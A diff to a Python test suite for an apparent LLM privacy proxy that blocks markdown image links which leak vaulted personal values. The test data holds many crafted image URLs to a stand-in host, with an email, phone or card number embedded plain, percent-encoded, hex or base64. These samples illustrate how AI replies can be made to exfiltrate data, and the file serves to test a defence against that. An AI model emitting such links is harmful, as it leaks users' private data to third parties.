@@ -7,21 +7,26 @@ address is complete, so the check reads the whole address however the provider c
 
 from __future__ import annotations
 
+import base64
 import json
 import random
 import re
+import secrets
 import time
 import tracemalloc
 from typing import List
+from urllib.parse import quote
 
 import httpx
 import pytest
 
 from llm_shield_proxy.core.config import settings
+from llm_shield_proxy.engines import crypto_vault
 from llm_shield_proxy.engines import vault as vault_module
 from llm_shield_proxy.engines.vault import Vault
 from llm_shield_proxy.streaming import native_formats, streaming
 from tests.test_text_sent_past_a_stream_window import CHANNELS, EMAIL, KEY, _ask, _body, _texts, client
+from tests.test_values_in_reply_urls import _chat
 
 BLOCKED = "[IMAGE_EXFILTRATION_BLOCKED]"
 LIMIT = getattr(streaming, "MAX_HELD_IMAGE", 2048)
@@ -73,6 +78,7 @@ def test_a_public_image_arrives_as_written(httpx_mock, channel):
     [
         "see ![a](https://e.example/[P_1]) end",
         "![](https://e.example/x?d=Gary)",
+        "![](https://e.example/x?w=8&d=%5BP%5F1%5D) and ![](https://e.example/leak?w=800&h=600)",
         "![(404)555-0123x9](https://e.example/(404)555-0123x9/p.png) end",
         "![one](https://e.example/1.png)![two](https://e.example/[P_1].png)\n![x](https://e.example/Gary) z",
         "wait! ![a [b] c](http://e.example/[P_1]) and [link](https://e.example/[P_1])",
@@ -175,6 +181,95 @@ def test_an_address_is_blocked_only_for_a_value_of_four_characters_or_more(count
     assert blocked("later-value")
     vault.load_state({**vault.dump_state(), "original_to_token": {"other": "[O]"} | {f"n{n:04}": "" for n in range(count + 50)}})
     assert blocked("other") and not blocked("later-value")
+
+
+def _signature(rng: random.Random, letters: str, size: int) -> str:
+    return "".join(rng.choices(letters, k=size))
+
+
+PICTURES = ["https://cdn.acme.com/logo.png", "https://quickchart.io/chart?c={type:'bar'}"]
+
+
+def _ordinary_addresses() -> List[str]:
+    rng = random.Random(7)
+    word, digits = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789", "0123456789abcdef"
+    chart = "{type:'bar',data:{labels:['Q1','Q2'],datasets:[{label:'Sales',data:[12,19]}]}}"
+    s3 = "https://bucket.s3.amazonaws.com/a/photo.png?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Date=20261223T101500Z&X-Amz-Expires=3600"
+    return [
+        f"https://quickchart.io/chart?c={quote(chart, safe='')}",
+        f"https://quickchart.io/chart?w=500&h=300&c={chart}",
+        "https://images.example/photo-15?w=800&h=600&fit=crop",
+        f"{s3}&X-Amz-Security-Token={quote(_signature(rng, word + '+/', 700), safe='')}&X-Amz-Signature={_signature(rng, digits, 64)}",
+        f"https://storage.googleapis.com/b/p.png?X-Goog-Expires=900&X-Goog-Signature={_signature(rng, digits, 512)}",
+        f"https://acct.blob.core.windows.net/c/p.png?sv=2024-11-04&se=2026-12-24T00%3A00%3A00Z&sig={quote(_signature(rng, word + '+/', 43), safe='')}%3D",
+        f"https://raw.example/o/r/main/p.png?token={_signature(rng, word, 29)}",
+        "https://img.example/logo.png?v=3",
+        *PICTURES,
+        "https://img.example/leak-detection/pipe.png",
+    ]
+
+
+@pytest.mark.parametrize("size", [0, 1, 8])
+@pytest.mark.parametrize("mode", ["SYNTHETIC", "STRUCTURAL_TAG", "STATELESS_CRYPTO"])
+def test_an_ordinary_picture_is_shown(httpx_mock, monkeypatch, mode, size):
+    monkeypatch.setattr(settings, "SHIELD_ENCRYPTION_KEY", secrets.token_hex(32))
+    crypto_vault.zeroize_crypto_material()
+    reply = "\n".join(f"![a]({address})" for address in _ordinary_addresses())
+    assert _chat(httpx_mock, mode, reply, size)[0] == reply
+    # The same pictures beside a stand-in.
+    assert _chat(httpx_mock, mode, reply + "\nfor {} ok", size)[0] == f"{reply}\nfor {EMAIL} ok"
+    crypto_vault.zeroize_crypto_material()
+
+
+@pytest.mark.parametrize("session", [None, "picture-session"])
+@pytest.mark.parametrize("size", [0, 5])
+@pytest.mark.parametrize("address", PICTURES)
+def test_a_picture_stays_with_and_without_a_value_after_it(httpx_mock, address, size, session):
+    for reply in (f"![a]({address})", f"![a]({address}) for {{}} now"):
+        assert _chat(httpx_mock, "SYNTHETIC", reply, size, session=session)[0] == reply.replace("{}", EMAIL)
+
+
+@pytest.mark.parametrize("size", [0, 1, 8])
+@pytest.mark.parametrize("mode", ["SYNTHETIC", "STRUCTURAL_TAG"])
+def test_an_address_that_holds_the_value_is_blocked_in_every_form(httpx_mock, mode, size):
+    raw = EMAIL.encode()
+    forms = [EMAIL, quote(EMAIL, safe=""), "".join(f"%{b:02x}" for b in raw), raw.hex(), raw.hex().upper()]
+    for before in (b"", b"a", b"ab"):
+        forms += [base64.b64encode(before + raw).decode(), base64.urlsafe_b64encode(before + raw).decode().rstrip("=")]
+    forms += [quote(base64.b64encode(raw + b"?").decode(), safe="")]
+    replies = [f"![a](https://e.example/{place}{form})" for form in forms for place in ("x?w=8&d=", "x/", "abc/d-")]
+    text, _tag = _chat(httpx_mock, mode, "\n".join(replies), size)
+    assert text.split("\n") == [f"![a]({BLOCKED})"] * len(replies)
+
+
+@pytest.mark.parametrize("count", [1, 300])
+def test_a_value_with_a_bracket_is_found_where_the_address_ends(count):
+    vault = _vault(**{f"[X_{n}]": f"value {n}" for n in range(count)}, PHONE="(212)555-0147", SHORT="(1)-22-333")
+    for address, hit in (("x?d=(212)555-0147", True), ("x/(212)555-0147", True), ("x?d=(212&y=1", False), ("p_(1)-9", False)):
+        reply = f"![a](https://e.example/{address})"
+        checked = vault.block_image_exfiltration(reply)
+        assert (BLOCKED in checked) is hit and "".join(_pieces(vault, list(reply))) == checked, address
+
+
+@pytest.mark.parametrize("count", [1, 300])
+def test_a_short_number_counts_only_where_it_stands_alone(count):
+    card, number = "4242424242424242", "31245"
+    vault = _vault(**{f"[X_{n}]": f"value {n}" for n in range(count)}, NUMBER=number, CARD=card)
+    encoded = [base64.b64encode(number.encode()).decode(), b"a31245".hex()]
+    held = ["31245/p.png", "31245", "x?zip=31245&w=8", "x?a_31245.png", "x?c=%2231245%22", "x?c=a%2031245%20b", *encoded, "x?d=a" + card]
+    for address in held + ["x?sig=9f31245ab", "x?t=1631245", "photo-31245678", "é31245", "x?c=a%2F931245"]:
+        reply = f"![a](https://e.example/{address})"
+        checked = vault.block_image_exfiltration(reply)
+        assert (BLOCKED in checked) is (address in held), address
+        assert "".join(_pieces(vault, list(reply))) == checked, address
+
+
+@pytest.mark.parametrize("count", [1, 300])
+def test_an_address_with_an_encoded_stand_in_or_value_is_blocked(count):
+    vault = _vault(**{f"[X_{n}]": f"value {n}" for n in range(count)})
+    addresses = ["c=%7Blabels%3A%5B'Gary'%5D%7D", "c=%5BP_1%5D", "c=%5BEMAIL_REDACTED%5D", "to=value+0", "to=value%200"]
+    for address in addresses:
+        assert vault.block_image_exfiltration(f"![a](https://e.example/x?{address})") == f"![a]({BLOCKED})", address
 
 
 def test_the_check_reads_the_values_of_a_large_session_once():
@@ -419,14 +514,14 @@ def test_the_check_finds_what_one_plain_pattern_finds():
     vault = Vault(synthetic=False)
     vault._register_restorable("wxyz", "[P_1]")
     parts = ["![", "](", "](https://e.example/", "https://", "http://a", "[", "]", ")", "(", " ", "!", "\n", "\r", "\u2028", "a"]
-    parts += ["?", "LEAK", "wxyz", "![a](https://e.example/", "![a](https://e.example/wxyz)", "![a](https://e.example/1.png)"]
+    parts += ["?", "wxyz", "![a](https://e.example/", "![a](https://e.example/wxyz)", "![a](https://e.example/1.png)"]
     for seed in range(5000):
         rng = random.Random(seed)
         text = "".join(rng.choices(parts, k=rng.randint(1, 14)))
         images = list(plain.finditer(text))
         expected, done = "", 0
         for image in images:
-            hit = "?" in image[2] or "leak" in image[2].lower() or "wxyz" in image[2]
+            hit = "wxyz" in image[2]
             expected += text[done : image.start(2)] + (BLOCKED if hit else image[2])
             done = image.end(2)
         after = max(images[-1].end() if images else 0, text.rfind("\n") + 1)
